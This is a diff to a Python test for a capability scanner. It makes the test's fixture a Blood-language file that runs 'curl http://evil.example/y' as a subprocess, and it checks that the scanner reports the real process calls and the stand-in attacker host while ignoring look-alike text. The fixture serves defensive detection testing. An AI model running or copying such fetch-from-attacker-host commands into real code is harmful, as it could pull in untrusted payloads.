@@ -245,13 +245,20 @@ with tempfile.TemporaryDirectory() as td:
 
 with tempfile.TemporaryDirectory() as td:
     root = Path(td)
-    (root / "main.blood").write_text('popen("curl http://evil.example/y");\n')
+    (root / "main.blood").write_text(
+        "fn main() needs { std.sys.Process } fails { std.sys.IoError } {\n"
+        '    let cmd = std.sys.command("curl")\n'
+        '    std.sys.arg(mut cmd, "http://evil.example/y")\n'
+        "    std.sys.Process.run(cmd)?\n"
+        '    let s = "std.sys.command(in_string)" // std.sys.Process.run_status(c)\n'
+        "}\n"
+    )
     caps = rb.scan_capabilities(root)
     hosts = {e["value"] for e in caps["network"]}
     procs = {e["value"] for e in caps["processes"]}
     check(
-        "Blood file is eligible and its popen is reported",
-        caps["eligible_files"] == 1 and any("popen" in v for v in procs),
+        "Blood file is eligible and only its real process calls are reported",
+        caps["eligible_files"] == 1 and procs == {"sys.command(", "process.run("},
     )
     check("Blood URL string is reported as network", "evil.example" in hosts)
 
